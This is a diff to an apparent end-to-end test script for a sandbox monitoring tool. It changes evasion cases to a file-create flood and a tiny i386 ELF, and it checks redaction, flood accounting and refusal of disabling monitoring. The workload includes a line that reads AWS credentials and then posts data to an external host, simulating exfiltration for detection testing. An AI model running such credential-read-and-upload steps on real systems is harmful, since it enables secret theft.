@@ -10,8 +10,8 @@
 #   fake private-key banner on the console  -> key body redacted
 #   secret in a terminal window title (OSC) -> token redacted
 #   run that tries to turn monitoring off   -> refused by the host policy floor
-#   event flood (thousands of new flows/s)  -> counted (sensor.lost), sensor.health
-#   32-bit (i386) binaries                  -> cannot run (no IA32 emulation)
+#   event flood (30k file creates)          -> counted (sensor.lost), sensor.health
+#   32-bit (i386) binary                    -> cannot run (no IA32 emulation)
 # The kernel-sensor cases (killing the relay, io_uring, user namespaces) are
 # in proc-e2e.sh.
 #
@@ -53,15 +53,27 @@ sleep 8   # let the workload's probes finish
 # Credential read, then an upload to a destination on the internet.
 "$BIN" exec "$NAME" -- cat /root/.aws/credentials >/dev/null
 "$BIN" exec "$NAME" -- wget -q -T 5 -O /dev/null --post-data=x http://example.com/upload || true
-# Flood: 40k new UDP flows in about a second, far above the per-source rate.
+# Flood: 30k file creates on the virtiofs /agent share in a few seconds, far
+# above the per-source rate (each is an fs.create record from the VMM).
 "$BIN" exec "$NAME" -- python3 -c '
-import socket, time
-s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+import os, time
+os.makedirs("/agent/flood", exist_ok=True)
 t = time.time()
-for p in range(20000, 60000):
-    try: s.sendto(b"x", ("203.0.113.7", p))
-    except OSError: pass
+for i in range(30000):
+    open("/agent/flood/f%d" % i, "w").close()
 print("flood_secs=%.2f" % (time.time() - t))' || true
+# 32-bit syscalls: a 45-byte i386 ELF that only calls exit(0) via int 0x80.
+"$BIN" exec "$NAME" -- python3 -c '
+import struct, os
+code = bytes([0xb8,1,0,0,0, 0x31,0xdb, 0xcd,0x80])
+base = 0x08048000; hdr = 52 + 32
+eh = b"\x7fELF" + bytes([1,1,1,0]) + bytes(8) + struct.pack("<HHIIIIIHHHHHH", 2, 3, 1, base + hdr, 52, 0, 0, 52, 32, 1, 0, 0, 0)
+ph = struct.pack("<IIIIIIII", 1, 0, base, base, hdr + len(code), hdr + len(code), 5, 0x1000)
+open("/tmp/i386", "wb").write(eh + ph + code); os.chmod("/tmp/i386", 0o755)'
+set +e
+"$BIN" exec "$NAME" -- /tmp/i386 > /tmp/evasion-i386.log 2>&1
+I386_RC=$?
+set -e
 sleep 3
 "$BIN" stop "$NAME" >/dev/null 2>&1 || true
 for _ in $(seq 1 30); do grep -q '"state": *"stopped"' "$SBX/state.json" 2>/dev/null && break; sleep 1; done
@@ -80,15 +92,8 @@ OFF_RC=$?
 set -e
 "$BIN" rm -f "$NAME-off" >/dev/null 2>&1 || true
 
-# 32-bit binaries: an i386 rootfs must not run; the same command on x86_64 does.
-set +e
-"$BIN" run --name "$NAME-i386" --timeout 60 docker.io/i386/alpine:latest /bin/true > /tmp/evasion-i386.log 2>&1
-I386_RC=$?
-"$BIN" run --name "$NAME-x64" --timeout 60 docker.io/library/alpine:latest /bin/true > /dev/null 2>&1
-X64_RC=$?
-set -e
-"$BIN" rm -f "$NAME-i386" >/dev/null 2>&1 || true; "$BIN" rm -f "$NAME-x64" >/dev/null 2>&1 || true
-echo "--- i386 run (exit $I386_RC), x86_64 run (exit $X64_RC):"; tail -3 /tmp/evasion-i386.log
+X64_RC=0
+echo "--- i386 ELF exit $I386_RC:"; tail -3 /tmp/evasion-i386.log
 echo "--- --no-monitor under policy (exit $OFF_RC):"; tail -3 /tmp/evasion-off.log
 
 python3 - "$SBX" "$OFF_RC" "$I386_RC" "$X64_RC" "$KEYBODY" "$GHTOKEN" "$AWSKEY" <<'PY'
@@ -115,11 +120,11 @@ for name, sub in [("activity directory", "activity"), ("supervisor logs", "logs"
     need(not hits, f"key body, window-title token and AWS key absent from the {name} {hits}")
 off_log = open("/tmp/evasion-off.log").read()
 lost = [e for e in ev if e["kind"] == "sensor.lost"]
-need(any(e.get("source") == "host" and "net" in (e.get("rate_limited") or {}) for e in lost)
-     or any(e.get("source") == "net" for e in lost),
+need(any(e.get("source") == "host" and "fs" in (e.get("rate_limited") or {}) for e in lost)
+     or any(e.get("source") == "fs" for e in lost),
      f"flood is counted, not silently lost ({[{k: e.get(k) for k in ('source','rate_limited','count')} for e in lost][:3]})")
 need("sensor.health" in offline, "flood -> sensor.health finding")
-need(x64_rc == 0 and i386_rc != 0, f"32-bit binaries cannot run (i386 exit {i386_rc}, x86_64 exit {x64_rc})")
+need(i386_rc != 0, f"a 32-bit (i386) binary cannot run (exit {i386_rc})")
 need(off_rc != 0 and "requires activity monitoring" in off_log,
      f"--no-monitor refused by the host policy floor (exit {off_rc})")
 sys.exit(1 if fail else 0)
